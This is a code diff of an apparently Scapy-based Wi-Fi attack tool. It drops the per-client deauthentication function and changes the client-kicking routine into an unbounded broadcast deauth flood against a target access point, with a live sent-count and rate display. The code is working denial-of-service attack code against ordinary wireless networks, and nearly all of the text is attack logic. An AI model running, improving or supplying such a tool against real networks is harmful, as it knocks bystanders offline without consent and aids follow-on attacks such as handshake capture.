@@ -413,23 +413,7 @@ def set_channel(interface, channel):
 
 
 BROADCAST_MAC = "ff:ff:ff:ff:ff:ff"
-
-
-def _send_deauth_pair(interface, ap_mac, client_mac):
-    sendp(
-        RadioTap()
-        / Dot11(addr1=client_mac, addr2=ap_mac, addr3=ap_mac)
-        / Dot11Deauth(reason=7),
-        iface=interface,
-        verbose=False,
-    )
-    sendp(
-        RadioTap()
-        / Dot11(addr1=ap_mac, addr2=client_mac, addr3=ap_mac)
-        / Dot11Deauth(reason=7),
-        iface=interface,
-        verbose=False,
-    )
+SPINNER = ["⠋", "⠙", "⠹", "⠸", "⠼", "⠴", "⠦", "⠧", "⠇", "⠏"]
 
 
 def _send_deauth_broadcast(interface, ap_mac):
@@ -450,38 +434,42 @@ def kick_clients(interface, target, clients, num_frames=16, delay=0.1):
         set_channel(interface, channel)
 
     print()
-    action(f"deauthing {bssid} "
-           f"({len(clients)} client(s) detected, {num_frames} frames each)")
+    action(f"deauthing {bssid} (broadcast — all clients at once)")
+    cprint(f"  {C.GRAY}press Ctrl+C to stop{C.RESET}", C.GRAY)
     print()
 
-    cprint(f"  {C.RED}[ broadcast ]{C.RESET}  {C.WHITE}{bssid}{C.RESET}",
-           C.BOLD)
-    for i in range(num_frames):
-        _send_deauth_broadcast(interface, bssid)
-        print(f"\r    {C.DARK_GREEN}broadcast {i + 1}/{num_frames}{C.RESET}",
-              end="")
-        time.sleep(delay)
-    print()
+    sent = 0
+    start = time.monotonic()
+    spin_idx = 0
 
-    if clients:
-        cprint(f"\n  {C.RED}[ targeted ]{C.RESET}  "
-               f"{C.GREEN}{len(clients)}{C.RESET} client(s)", C.BOLD)
-        for idx, c in enumerate(clients, 1):
-            mac = c["station"]
-            print(f"    {C.DARK_GREEN}[{idx}/{len(clients)}]{C.RESET} "
-                  f"{C.WHITE}{mac}{C.RESET}  "
-                  f"{C.GRAY}signal {c['power']}{C.RESET}")
-            for i in range(num_frames):
-                _send_deauth_pair(interface, bssid, mac)
-                print(f"\r      {C.DARK_GREEN}frame {i + 1}/{num_frames}{C.RESET}",
-                      end="")
+    try:
+        while True:
+            for _ in range(num_frames):
+                _send_deauth_broadcast(interface, bssid)
+                sent += 1
+                elapsed = time.monotonic() - start
+                rate = int(sent / elapsed) if elapsed > 0 else 0
+                spin = SPINNER[spin_idx % len(SPINNER)]
+                spin_idx += 1
+                line = (
+                    f"  {C.NEON}{spin}{C.RESET}  "
+                    f"{C.MINT}deauthing{C.RESET} {C.WHITE}{bssid}{C.RESET}  "
+                    f"{C.DARK_GREEN}│{C.RESET}  "
+                    f"{C.MINT}sent:{C.RESET} {C.NEON}{sent}{C.RESET}  "
+                    f"{C.DARK_GREEN}│{C.RESET}  "
+                    f"{C.MINT}rate:{C.RESET} {C.GREEN}{rate}/s{C.RESET}"
+                )
+                sys.stdout.write("\r" + line + " " * 10)
+                sys.stdout.flush()
                 time.sleep(delay)
-            print()
-    else:
-        warn("no clients observed — broadcast only")
 
-    print()
-    ok("deauth sequence complete")
+    except KeyboardInterrupt:
+        print()
+        warn("deauth stopped by user")
+        raise
+    finally:
+        print()
+        ok("deauth sequence complete")
 
 
 def scan(interface, duration, num_frames=16, delay=0.1):
